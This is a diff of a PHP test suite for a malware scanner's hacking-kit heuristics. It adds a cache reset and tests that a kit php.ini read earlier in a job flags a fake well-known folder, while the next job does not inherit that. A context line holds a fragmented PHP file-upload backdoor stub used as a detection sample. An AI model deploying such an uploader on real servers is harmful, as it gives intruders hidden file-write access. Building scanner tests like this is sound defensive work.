@@ -32,7 +32,14 @@ $STUB = '<?php error_reporting(0); if(trim($_GET[' . "'f'" . ']) == ' . "'f'" . 
       . "'file'" . "]['tmp_name']; \$saw2 = '../'.\$_FILES['file']['name']; "
       . 'echo "<b>uploading</b>"; ' . 'move_uploaded' . '_file($saw1, $saw2); } ?>';
 
+// Each case is its own file in its own scan job. Changed on purpose
+// (2026-12-19): since 106dcbd a kit php.ini or .htaccess that is read is
+// remembered for its folder for the rest of the job, so the kit php.ini
+// evaluated at /home/acct/public_html/php.ini above made every later
+// public_html/well-known/x.php case "beside the kit's config" -- in a
+// directory no case had put it in. Gate on a9b3670: 3 FAILs here.
 $ev = function (string $path, string $content): ?string {
+    Heuristics::resetKitCache();
     $h = Heuristics::evaluate($path, $content);
     return $h['name'] ?? null;
 };
@@ -162,6 +169,16 @@ t_eq('fake_well_known', $ev('/home/acct/public_html/wp-content/well-known/acme-c
      'wp-content/well-known itself is where the kit put one: still found');
 t_eq(null, $ev('/home/acct/public_html/well-known/x.php', $inert),
      'a well-known with nothing of the kit about it is not enough');
+// Within ONE job the memory is the point (106dcbd, XFS order): the kit
+// php.ini read in the docroot, then deleted by the high policy before
+// well-known/x.php is read, still counts for that folder. A new job forgets.
+Heuristics::resetKitCache();
+Heuristics::evaluate('/home/acct/public_html/php.ini', $KIT_INI);
+t_eq('fake_well_known', (Heuristics::evaluate('/home/acct/public_html/well-known/x.php', $inert)['name'] ?? null),
+     'in the same job, a kit php.ini already read in the parent makes well-known/x.php the kit\'s');
+Heuristics::resetKitCache();
+t_eq(null, (Heuristics::evaluate('/home/acct/public_html/well-known/x.php', $inert)['name'] ?? null),
+     'the next job does not inherit it: no kit config on disk, nothing found');
 t_eq(null, $ev('/home/acct/public_html/well-known/acme-challenge/q/x.php', $inert),
      'one single-letter directory is not the kit\'s chain (a/b/c/d)');
 t_eq('fake_well_known', $ev('/home/acct/public_html/well-known/discovery/k3m9x2p/a8b7c6d/x.php', $inert),
